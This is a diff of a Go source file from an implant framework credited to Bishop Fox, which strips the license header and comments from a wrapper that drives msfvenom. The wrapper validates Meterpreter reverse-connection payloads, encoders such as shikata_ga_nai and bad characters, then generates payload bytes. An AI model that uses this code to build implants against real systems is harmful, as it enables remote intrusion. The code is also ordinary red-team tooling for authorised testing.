@@ -1,22 +1,5 @@
 package msf
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2019  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"bytes"
@@ -37,20 +20,17 @@ const (
 var (
 	msfLog = log.NamedLogger("msf", "venom")
 
-	// ValidArches - Support CPU architectures
 	ValidArches = map[string]bool{
 		"x86": true,
 		"x64": true,
 	}
 
-	// ValidEncoders - Valid MSF encoders
 	ValidEncoders = map[string]bool{
 		"":                   true,
 		"x86/shikata_ga_nai": true,
 		"x64/xor_dynamic":    true,
 	}
 
-	// ValidPayloads - Valid payloads and OS combos
 	validPayloads = map[string]map[string]bool{
 		"windows": {
 			"meterpreter_reverse_http":  true,
@@ -103,7 +83,6 @@ var (
 	}
 )
 
-// VenomConfig -
 type VenomConfig struct {
 	Os         string
 	Arch       string
@@ -117,35 +96,27 @@ type VenomConfig struct {
 	Luri       string
 }
 
-// Version - Return the version of MSFVenom
 func Version() (string, error) {
 	stdout, err := consoleCmd([]string{"--version"})
 	return string(stdout), err
 }
 
-// VenomPayload - Generates an MSFVenom payload
 func VenomPayload(config VenomConfig) ([]byte, error) {
-	// Check if msfvenom is in the path
 	if _, err := exec.LookPath(venomBin); err != nil {
 		return nil, fmt.Errorf("msfvenom not found in PATH")
 	}
-	// OS
 	if _, ok := validPayloads[config.Os]; !ok {
 		return nil, fmt.Errorf("%s", fmt.Sprintf("Invalid operating system: %s", config.Os))
 	}
-	// Arch
 	if _, ok := ValidArches[config.Arch]; !ok {
 		return nil, fmt.Errorf("%s", fmt.Sprintf("Invalid arch: %s", config.Arch))
 	}
-	// Payload
 	if _, ok := validPayloads[config.Os][config.Payload]; !ok {
 		return nil, fmt.Errorf("%s", fmt.Sprintf("Invalid payload: %s", config.Payload))
 	}
-	// Encoder
 	if _, ok := ValidEncoders[config.Encoder]; !ok {
 		return nil, fmt.Errorf("%s", fmt.Sprintf("Invalid encoder: %s", config.Encoder))
 	}
-	// Check format
 	if _, ok := validFormats[config.Format]; !ok {
 		return nil, fmt.Errorf("%s", fmt.Sprintf("Invalid format: %s", config.Format))
 	}
@@ -156,7 +127,6 @@ func VenomPayload(config VenomConfig) ([]byte, error) {
 	}
 	payload := strings.Join([]string{target, config.Payload}, sep)
 
-	// LURI handling for HTTP stager
 	luri := config.Luri
 	if luri != "" {
 		luri = fmt.Sprintf("LURI=%s", luri)
@@ -175,11 +145,8 @@ func VenomPayload(config VenomConfig) ([]byte, error) {
 	if luri != "" {
 		args = append(args, luri)
 	}
-	// Check badchars for stager
 	if len(config.BadChars) > 0 {
 		for _, b := range config.BadChars {
-			// using -b instead of --bad-chars
-			// as it made msfvenom crash on my machine
 			badChars := fmt.Sprintf("-b %s", b)
 			args = append(args, badChars)
 		}
@@ -198,7 +165,6 @@ func VenomPayload(config VenomConfig) ([]byte, error) {
 	return venomCmd(args)
 }
 
-// venomCmd - Execute a msfvenom command
 func venomCmd(args []string) ([]byte, error) {
 	msfLog.Printf("%s %v", venomBin, args)
 	cmd := exec.Command(venomBin, args...)
@@ -217,7 +183,6 @@ func venomCmd(args []string) ([]byte, error) {
 	return stdout.Bytes(), err
 }
 
-// consoleCmd - Execute a msfvenom command
 func consoleCmd(args []string) ([]byte, error) {
 	cmd := exec.Command(consoleBin, args...)
 	stdout := new(bytes.Buffer)
@@ -234,7 +199,6 @@ func consoleCmd(args []string) ([]byte, error) {
 	return stdout.Bytes(), err
 }
 
-// Arch - Convert golang arch to msf arch
 func Arch(arch string) string {
 	if arch == "amd64" {
 		return "x64"
